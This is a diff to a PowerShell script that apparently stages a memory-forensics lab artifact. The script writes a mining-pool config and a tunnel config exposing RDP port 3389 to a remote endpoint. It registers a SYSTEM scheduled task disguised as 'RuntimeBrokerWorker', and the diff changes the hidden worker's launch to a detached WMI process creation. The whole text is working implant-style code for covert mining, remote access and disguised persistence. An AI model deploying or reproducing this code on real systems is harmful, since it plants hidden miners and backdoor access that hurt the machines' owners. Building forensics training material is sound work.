@@ -12,7 +12,7 @@ New-Item -ItemType Directory -Force -Path $workDir | Out-Null
     '    proto: tcp'
     '    addr: 3389'
     '    bind_tls: true'
-    '    remote_endpoint: "tcp://10.10.10.1:4443"'
+    '    remote_endpoint: "tcp://192.168.213.1:4443"'
 ) | Set-Content -Path (Join-Path $workDir 'edge-tunnel.yml') -Encoding UTF8
 
 @(
@@ -21,7 +21,7 @@ New-Item -ItemType Directory -Force -Path $workDir | Out-Null
     '  "cpu": { "enabled": false, "max-threads-hint": 1 },'
     '  "pools": ['
     '    {'
-    '      "url": "10.10.10.1:3333",'
+    '      "url": "192.168.213.1:3333",'
     '      "user": "edge-worker-node01",'
     '      "tls": false'
     '    }'
@@ -49,13 +49,14 @@ $trigger = New-ScheduledTaskTrigger -Daily -At '03:45'
 $principal = New-ScheduledTaskPrincipal -UserId 'SYSTEM' -LogonType ServiceAccount -RunLevel Highest
 Register-ScheduledTask -TaskName 'RuntimeBrokerWorker' -Action $action -Trigger $trigger -Principal $principal -Force | Out-Null
 
-# Keep benign low-CPU resident worker alive in RAM so Volatility 3 pslist/cmdline captures it verbatim
-$proc = Start-Process -FilePath 'C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe' -ArgumentList @(
-    '-NoProfile',
-    '-WindowStyle', 'Hidden',
-    '-File', $workerScript,
-    '-Config', 'C:\ProgramData\RuntimeBroker\worker-pool.json',
-    '-TunnelConfig', 'C:\ProgramData\RuntimeBroker\edge-tunnel.yml'
-) -WorkingDirectory $workDir -WindowStyle Hidden -PassThru
+# Keep benign low-CPU resident worker alive in RAM via detached WMI launch so caller returns immediately
+$workerCmd = "C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe -NoProfile -WindowStyle Hidden -File `"$workerScript`" -Config C:\ProgramData\RuntimeBroker\worker-pool.json -TunnelConfig C:\ProgramData\RuntimeBroker\edge-tunnel.yml"
+$wmiRes = Invoke-CimMethod -ClassName Win32_Process -MethodName Create -Arguments @{
+    CommandLine = $workerCmd
+    CurrentDirectory = $workDir
+}
+if ($wmiRes.ReturnValue -ne 0) {
+    throw "Failed to launch resident worker via Win32_Process.Create (ReturnValue=$($wmiRes.ReturnValue))"
+}
 
-Write-Output "Resident worker active (PID=$($proc.Id))"
+Write-Output "Resident worker active (PID=$($wmiRes.ProcessId))"
